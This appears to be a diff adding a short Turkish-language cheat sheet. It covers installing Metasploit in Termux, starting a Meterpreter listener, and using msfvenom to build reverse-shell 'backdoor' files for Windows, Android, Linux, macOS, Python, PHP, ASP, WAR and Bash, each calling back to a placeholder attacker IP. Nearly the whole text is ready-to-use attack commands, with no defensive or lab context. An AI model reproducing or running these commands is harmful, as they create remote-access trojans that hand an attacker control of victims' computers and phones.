@@ -1,0 +1,54 @@
+kurulum
+---------------------------------------------------------------
+git clone https://github.com/gushmazuko/metasploit_in_termux.git
+
+cd metasploit_in_termux
+
+bash metasploit.sh
+---------------------------------------------------------------
+
+kullanım 
+---------------------------------------------------------------
+msfconsole
+use exploit/multi/handler
+set payload android/meterpreter/reverse_tcp
+set LHOST Your_Ip
+set LPORT 4444
+exploit
+-------------------------------------------------------------
+
+BackDoor Oluşturma
+-------------------------------------------------------------
+Windows:
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=Your_IP LPORT=4444 -f exe > hack.exe
+
+Android:
+msfvenom -p android/meterpreter/reverse_tcp LHOST=Your_IP LPORT=4444 R > hack.apk
+
+Linux:
+msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=Your_IP LPORT=4444 -f elf > hack.elf
+-------------------------------------------------------------
+Diğer:
+
+MacOS:
+msfvenom -p osx/x86/shell_reverse_tcp LHOST=Your_IP LPORT=4444 -f macho > hack.macho
+
+Python Script:
+msfvenom -p python/meterpreter/reverse_tcp LHOST=Your_IP LPORT=4444 -f raw > hack.py
+
+PHP Backdoor:
+msfvenom -p php/meterpreter_reverse_tcp LHOST=Your_IP LPORT=4444 -f raw > hack.php
+
+ASP (Windows Server için):
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=Your_IP LPORT=4444 -f asp > hack.asp
+
+War (Java uygulamaları için):
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=Your_IP LPORT=4444 -f war > hack.war
+
+Bash Script:
+msfvenom -p cmd/unix/reverse_bash LHOST=Your_IP LPORT=4444 -f raw > hack.sh
+------------------------------------------------------------
+
+
+
+
